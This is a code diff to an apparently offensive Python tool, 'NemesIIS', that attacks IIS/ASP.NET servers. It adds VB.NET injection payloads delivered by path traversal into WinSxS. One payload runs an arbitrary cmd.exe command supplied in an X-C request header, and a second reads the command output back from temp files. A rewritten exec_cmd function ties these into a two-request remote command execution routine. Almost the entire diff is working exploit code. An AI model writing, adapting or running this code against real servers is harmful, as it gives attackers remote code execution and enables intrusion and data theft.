@@ -296,6 +296,39 @@ def vb_body(nonce, quote=UQ, sep=LS):
         f"'{nonce}"
     )
 
+
+def vb_spawn(quote=UQ, sep=LS):
+    """Spawn payload: runs cmd from X-C header, output to temp files."""
+    return (
+        f'{quote},1){sep}'
+        f'#If P=0{sep}'
+        f'End Sub{sep}'
+        f'Shared Sub New{sep}'
+        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo("cmd",HttpContext.Current.Request.Headers("X-C")) With{{.UseShellExecute=False}}).WaitForExit(){sep}'
+        f'End Sub{sep}'
+        f'Sub R(__ctrl){sep}'
+        f'#Const P=1{sep}'
+        f'#EndIf{sep}'
+    )
+
+def vb_read(quote=UQ, sep=LS):
+    """Read payload: reads temp files and writes to response."""
+    return (
+        f'{quote},1){sep}'
+        f'#If P=0{sep}'
+        f'End Sub{sep}'
+        f'Shared Sub New{sep}'
+        f'Dim r=HttpContext.Current.Response{sep}'
+        f'Dim t=System.IO.Path.GetTempPath{sep}'
+        f'r.WriteFile(t & "o"){sep}'
+        f'r.WriteFile(t & "e"){sep}'
+        f'r.End{sep}'
+        f'End Sub{sep}'
+        f'Sub R(__ctrl){sep}'
+        f'#Const P=1{sep}'
+        f'#EndIf{sep}'
+    )
+
 def build_path_dinosn(vb, winsxs_dir, nonce=""):
     """dinosn path: /... traversal to WinSxS, body marker."""
     enc = urllib.parse.quote(vb, safe="")
@@ -318,9 +351,8 @@ def build_path(vb, winsxs, depth=14, pad="s", token="/(X(A))/", dbl=False):
     return f"{token}:{enc}'{winsxs}/{pad_seg}/..?\\{back}?x"
 
 # ── HTTP ────────────────────────────────────────────────
-def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None):
-    """Raw socket request. proxy format: host:port"""
-    """Raw socket request for exact percent-encoding control."""
+def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None, extra_headers=None):
+    """Raw socket request. proxy format: host:port. extra_headers: dict of additional headers."""
     parsed = urlsplit(url)
     if parsed.scheme not in ("http", "https") or not parsed.hostname:
         return None, {}, b"invalid url"
@@ -328,11 +360,16 @@ def raw_request(url, path, timeout=20, verify=False, verbose=False, proxy=None):
     port = parsed.port or (443 if parsed.scheme == "https" else 80)
     host_hdr = f"{host}:{port}" if parsed.port else host
 
+    extra = ""
+    if extra_headers:
+        for k, v in extra_headers.items():
+            extra += f"{k}: {v}\r\n"
     req = (
         f"GET {path} HTTP/1.1\r\n"
         f"Host: {host_hdr}\r\n"
         "User-Agent: Mozilla/5.0 (NemesIIS)\r\n"
         "Accept: */*\r\n"
+        f"{extra}"
         "Connection: close\r\n"
         "\r\n"
     ).encode("ascii")
@@ -366,7 +403,7 @@ def baseline(url, timeout=15, verify=False):
         "elapsed": None
     }
 
-def request(url, path, timeout=20, verify=False, verbose=False):
+def request(url, path, timeout=20, verify=False, verbose=False, extra_headers=None):
     """Standard urllib request."""
     full = url.rstrip("/") + path
     if verbose:
@@ -521,42 +558,47 @@ def check(url, timeout=15, verify=False, depth=14,
 
 # ── Exec ────────────────────────────────────────────────
 def exec_cmd(url, cmd, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False):
+    """Two-request command execution: spawn + read."""
     nonce = rand_marker(8)
     do_req = raw_request if use_raw else request
-
-    if use_body and winsxs:
-        vb = vb_cmd_body(cmd, nonce)
+    
+    # Get winsxs dir name
+    if winsxs:
         dname = winsxs.split("/Windows/WinSxS/")[-1].split("/")[0] if "/WinSxS/" in str(winsxs) else winsxs
-        path = build_path_dinosn(vb, dname)
     else:
-        vb = vb_cmd(cmd, nonce)
-        ws = winsxs or WINSxS[0]
-        path = build_path(vb, ws, depth, token=token)
-
-    status, headers, body = do_req(url, path, timeout, verify)
-
+        dname = WINSXS_DIRS[0]
+    
+    # Build command line with output redirection
+    cmdline = f'/c ({cmd}) > %TEMP%\\o 2> %TEMP%\\e & echo NEMESIIS-END>>%TEMP%\\o'
+    
+    # Request 1: Spawn
+    vb_s = vb_spawn()
+    path_s = build_path_dinosn(vb_s, dname)
+    
+    # Add X-C header to raw_request
+    status1, headers1, body1 = do_req(url, path_s, timeout, verify, extra_headers={"X-C": cmdline})
+    
+    if status1 is None or status1 >= 400:
+        return status1, None, f"spawn failed: HTTP {status1}"
+    
+    # Small delay for command to complete
+    time.sleep(0.5)
+    
+    # Request 2: Read
+    vb_r = vb_read()
+    path_r = build_path_dinosn(vb_r, dname)
+    
+    status2, headers2, body2 = do_req(url, path_r, timeout, verify)
+    
     out = err = None
-    if status is not None:
-        body_str = body.decode(errors="ignore") if body else ""
-        if "OUT:" in body_str:
-            try:
-                b64 = body_str.split("OUT:")[1].split()[0]
-                out = base64.b64decode(b64).decode("utf-8", errors="replace")
-            except Exception:
-                out = body_str.split("OUT:")[1][:500]
-        elif "ERR:" in body_str:
-            err = body_str.split("ERR:")[1][:200]
-        else:
-            for k, v in headers.items():
-                kl = k.lower()
-                if kl == "x-out":
-                    try:
-                        out = base64.b64decode(v).decode("utf-8", errors="replace")
-                    except Exception:
-                        out = v
-                elif kl == "x-err":
-                    err = v
-    return status, out, err
+    if status2 is not None and body2:
+        body_str = body2.decode(errors="ignore")
+        # Remove end marker
+        if "NEMESIIS-END" in body_str:
+            body_str = body_str.split("NEMESIIS-END")[0]
+        out = body_str.strip() if body_str.strip() else None
+    
+    return status2, out, err
 
 def interactive(url, timeout=20, verify=False, depth=14, winsxs=None, token="/(X(A))/", use_body=False, use_raw=False):
     print()
